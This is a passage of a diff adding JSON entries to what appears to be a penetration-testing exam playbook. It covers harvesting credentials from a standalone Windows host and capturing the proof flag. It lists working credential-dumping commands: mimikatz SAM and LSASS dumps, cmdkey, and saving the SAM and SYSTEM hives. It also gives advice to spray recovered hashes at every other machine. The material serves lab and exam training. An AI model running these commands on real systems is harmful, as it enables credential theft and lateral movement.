+   },
+   {
+    "cmd": "cmdkey /list",
+    "explanation": "Stored credentials from Credential Manager, occasionally a plaintext password"
+   },
+   {
+    "cmd": "systeminfo | findstr /i \"domain\"",
+    "explanation": "WORKGROUP means standalone. A real domain name means you are in the AD workflow and the hashes may be domain credentials"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt",
+    "explanation": "Read the privileged flag, and screenshot it alongside whoami and the host's IP configuration in one frame"
+   }
+  ],
+  "links": [
+   {
+    "label": "Hash Format Reference",
+    "url": "https://claude.ai/artifact/RqCuPAD7DEThw8bKorjRPG"
+   }
+  ],
+  "tools": [
+   "mimikatz",
+   "impacket-secretsdump"
+  ],
+  "guides": [
+   {
+    "title": "Standalone vs domain-joined",
+    "text": "systeminfo shows WORKGROUP → standalone. A real domain name → domain-joined. If domain-joined: any creds you dump may be domain creds. Switch to AD Set: Windows Post-Exploitation for the full domain workflow."
+   },
+   {
+    "title": "Every cred gets sprayed",
+    "text": "Every hash and password from SAM/LSA/credman: spray against ALL other machines. Use nxc or nxc_plus for fast validation. Store in Loot."
+   }
+  ],
+  "kind": "check",
+  "objective": "Harvest the local credentials on a standalone Windows box, capture the proof properly, and confirm it really is standalone.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Admin or SYSTEM on the host - the SAM dump and the privileged flag both need it",
+    "need": "root"
+   },
+   {
+    "text": "A credential for that account",
+    "need": "cred"
+   },
+   {
+    "text": "A chosen host",
+    "need": "target"
+   }
+  ],
+  "expected": "secretsdump prints the SAM table and the LSA section. The systeminfo domain line reads WORKGROUP on a genuine standalone. The type command prints the flag contents, or \"Access is denied\" if you are not elevated, or a file-not-found message if the flag lives somewhere else on this box.",
+  "interpretation": "Proof capture is where exam points are actually lost, so treat the last command as the important one. The flag text on its own proves nothing: the screenshot has to show the flag contents together with the output of whoami and the host's IP configuration, in one frame, taken on that host. Take it the moment you are elevated and before you start pillaging, because a reverted box takes the flag with it and the second run is never as quick. The privileged flag is usually proof.txt on the Administrator desktop, which is what the command here assumes, while the unprivileged one sits on the compromised user's own desktop - check whether the box expects both before you call it finished. \"Access is denied\" on that path means you are not elevated, which is a completely different problem from the file not being there, and the two messages are easy to skim past. On the credential side, local SAM hashes authenticate only with local authentication, never with a domain prefix. And take the domain question seriously even here: if systeminfo shows a real domain rather than WORKGROUP, what you have just dumped may be domain material and the whole AD workflow opens up from this host.",
+  "decision": [
+   {
+    "set": "done",
+    "when": "Proof captured with whoami and the IP configuration in the same screenshot - this host is scored, whatever else you find"
+   },
+   {
+    "set": "done_find",
+    "when": "Hashes or stored credentials recovered - spray them at every other machine before assuming they are local-only"
+   },
+   {
+    "set": "done_none",
+    "when": "Dump clean, Credential Manager empty, nothing reusable off this host - a real result"
+   },
+   {
+    "set": "blocked",
+    "when": "Access denied on the SAM dump or the flag path - you are not elevated yet; finish privilege escalation first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"lsadump::sam\" \"exit\"",
+    "explanation": "Local SAM hashes read from the hive with mimikatz",
+    "note": "Needs SYSTEM, because the SAM hive is locked. Also heavily signatured - expect AV to remove the binary."
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\"",
+    "explanation": "In-memory credentials with mimikatz: NT hashes, Credential Manager plaintext and wdigest where enabled",
+    "note": "Needs SeDebugPrivilege from an elevated prompt. Reads LSASS, so it is the command most likely to be blocked."
+   },
+   {
+    "cmd": "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM sys.bak",
+    "explanation": "Save the hives and extract them on Kali - the offline route when mimikatz cannot run",
+    "note": "Needs an elevated shell. These two hives give the SAM; add SECURITY for LSA secrets."
+   }
+  ],
+  "install": "mimikatz is not on the target for you - transfer mimikatz.exe yourself. Kali ships a copy under /usr/share/windows-resources/mimikatz when that package is installed.",
+  "seeAlso": [
+   {
+    "id": "v3-sa-postwin",
+    "title": "Windows post-exploit — dump creds, check domain, pivot",
+    "why": "the AD version, which also checks domain membership"
+   }
+  ]
+ }
+]
